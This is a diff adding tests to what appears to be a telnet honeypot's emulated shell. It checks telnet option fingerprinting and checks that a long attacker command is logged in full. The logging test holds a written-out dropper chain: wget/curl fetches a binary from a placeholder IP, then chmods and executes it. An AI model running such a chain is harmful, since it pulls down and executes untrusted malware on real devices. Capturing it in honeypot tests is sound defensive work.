@@ -201,3 +201,19 @@ def test_binary_user_name_never_gets_in():
         (b"login: ", [b"x\r\n"]),
     ])
     assert recs[0]["detail"]["logged_in"] is False
+
+
+def test_full_dropper_command_is_kept():
+    from flensburg.shell import MAX_COMMAND_TEXT
+    assert MAX_COMMAND_TEXT >= 1000
+    s = Session(ShellConfig())
+    line = ("wget http://1.2.3.4:56674/i || curl -O http://1.2.3.4:56674/i; "
+            "chmod 777 i || (cp /bin/ls ii;cat i >ii); ./i; echo -e ADVMIJBR") + " #" + "x" * 300
+    s.run_line(line)
+    assert s.commands[-1] == line  # the whole chain, tail included, not cut at 300
+
+
+def test_telnet_options_fingerprint():
+    from flensburg.shell import telnet_options
+    assert telnet_options(b"\xff\xfe\x01\xff\xfd\x18root") == ["fe01", "fd18"]
+    assert telnet_options(b"root\r\n") == []
